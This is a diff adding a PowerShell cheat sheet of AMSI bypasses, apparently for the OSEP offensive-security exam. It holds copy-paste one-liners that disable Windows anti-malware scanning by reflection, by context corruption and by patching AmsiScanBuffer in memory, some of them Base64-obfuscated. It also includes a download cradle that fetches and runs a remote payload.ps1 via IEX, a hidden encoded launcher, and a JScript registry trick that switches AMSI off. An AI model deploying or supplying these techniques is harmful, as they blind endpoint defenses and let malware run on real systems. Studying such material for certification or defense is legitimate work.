@@ -1,0 +1,100 @@
+# ╔══════════════════════════════════════════════════════════════════════════════╗
+# ║           AMSI BYPASS QUICK REFERENCE - COPY & PASTE READY                   ║
+# ║                        OSEP EXAM CHEATSHEET                                  ║
+# ╚══════════════════════════════════════════════════════════════════════════════╝
+
+# ============================================================================
+# BYPASS #1 - amsiInitFailed (RECOMMENDED - Most Reliable)
+# ============================================================================
+
+# ONE-LINER (Single Line - Copy this entire line):
+$a='System.Management.Automation.A';$b='msiUtils';$c=[Ref].Assembly.GetType($a+$b);$d='amsiInit'+'Failed';$e=$c.GetField($d,'NonPublic,Static');$e.SetValue($null,$true)
+
+# MULTI-STEP (Run each line separately for stealth):
+# $a = 'System.Management.Automation.A'
+# $b = 'msiUtils'
+# $c = [Ref].Assembly.GetType($a+$b)
+# $d = 'amsiInit' + 'Failed'
+# $e = $c.GetField($d,'NonPublic,Static')
+# $e.SetValue($null,$true)
+
+# BASE64 VERSION (More obfuscated):
+$e=[Text.Encoding]::UTF8;$t=[Ref].Assembly.GetType($e.GetString([Convert]::FromBase64String('U3lzdGVtLk1hbmFnZW1lbnQuQXV0b21hdGlvbi5BbXNpVXRpbHM=')));$f=$t.GetField($e.GetString([Convert]::FromBase64String('YW1zaUluaXRGYWlsZWQ=')),'NonPublic,Static');$f.SetValue($null,$true)
+
+
+# ============================================================================
+# BYPASS #2 - amsiContext Corruption (Good Alternative)
+# ============================================================================
+
+# ONE-LINER (Single Line - Copy this entire line):
+$t=[Ref].Assembly.GetTypes()|?{$_.Name-like'*iUtils'};$f=$t.GetFields('NonPublic,Static')|?{$_.Name-like'*Context'};[IntPtr]$p=$f.GetValue($null);[Int32[]]$b=@(0);[System.Runtime.InteropServices.Marshal]::Copy($b,0,$p,1)
+
+# MULTI-STEP (Run each line separately for stealth):
+# $types = [Ref].Assembly.GetTypes()
+# $target = $types | Where-Object { $_.Name -like '*iUtils' }
+# $fields = $target.GetFields('NonPublic,Static')
+# $ctx = $fields | Where-Object { $_.Name -like '*Context' }
+# $ptr = [IntPtr]$ctx.GetValue($null)
+# [Int32[]]$buf = @(0)
+# [System.Runtime.InteropServices.Marshal]::Copy($buf, 0, $ptr, 1)
+
+
+# ============================================================================
+# BYPASS #3 - AmsiScanBuffer Patch (Test First - May Be Detected!)
+# ============================================================================
+
+# COMPACT VERSION (Uses Add-Type):
+Add-Type -TypeDefinition 'using System;using System.Runtime.InteropServices;public class W{[DllImport("kernel32")]public static extern IntPtr GetProcAddress(IntPtr h,string n);[DllImport("kernel32")]public static extern IntPtr LoadLibrary(string n);[DllImport("kernel32")]public static extern bool VirtualProtect(IntPtr a,uint s,uint p,out uint o);}';$a=[W]::GetProcAddress([W]::LoadLibrary("amsi.dll"),"AmsiScanBuffer");$o=0;[W]::VirtualProtect($a,6,0x40,[ref]$o)|Out-Null;[Runtime.InteropServices.Marshal]::Copy([byte[]](0xB8,0x57,0x00,0x07,0x80,0xC3),0,$a,6);[W]::VirtualProtect($a,6,0x20,[ref]$o)|Out-Null
+
+
+# ============================================================================
+# VERIFICATION - Run After Any Bypass
+# ============================================================================
+
+# Test if AMSI is bypassed (should NOT be blocked):
+'AmsiUtils'
+'Invoke-Mimikatz'
+
+
+# ============================================================================
+# COMBINED: AMSI BYPASS + DOWNLOAD CRADLE
+# ============================================================================
+
+# Run bypass then download and execute payload:
+$a='System.Management.Automation.A';$b='msiUtils';$c=[Ref].Assembly.GetType($a+$b);$d='amsiInit'+'Failed';$e=$c.GetField($d,'NonPublic,Static');$e.SetValue($null,$true);IEX(New-Object Net.WebClient).DownloadString('http://192.168.45.175/payload.ps1')
+
+
+# ============================================================================
+# ENCODED LAUNCHER (Use with msfvenom or manual encoding)
+# ============================================================================
+
+# Generate encoded command (run on Kali):
+# echo -n "AMSI_BYPASS_HERE;PAYLOAD_HERE" | iconv -t UTF-16LE | base64 -w 0
+
+# Execute encoded command:
+# powershell -nop -w hidden -enc BASE64_STRING_HERE
+
+
+# ============================================================================
+# JSCRIPT AMSI BYPASS (For HTA/JS payloads)
+# ============================================================================
+
+# Registry method (add to top of .js file):
+# var sh = new ActiveXObject('WScript.Shell');
+# var key = "HKCU\\Software\\Microsoft\\Windows Script\\Settings\\AmsiEnable";
+# try { var v = sh.RegRead(key); if(v!=0) throw 1; } catch(e) {
+#     sh.RegWrite(key, 0, "REG_DWORD");
+#     sh.Run("cscript -e:{F414C262-6AC0-11CF-B6D1-00AA00BBBB58} "+WScript.ScriptFullName,0,1);
+#     sh.RegWrite(key, 1, "REG_DWORD");
+#     WScript.Quit(1);
+# }
+
+
+# ============================================================================
+# REMEMBER FOR EXAM
+# ============================================================================
+# 1. Always run AMSI bypass FIRST before any payload
+# 2. Test in fresh PowerShell window each time
+# 3. If Bypass #3 gets detected, immediately switch to #1 or #2
+# 4. Combine with Metasploit stage encoding for best results
+# 5. Have all 3 bypasses ready - if one fails, try another
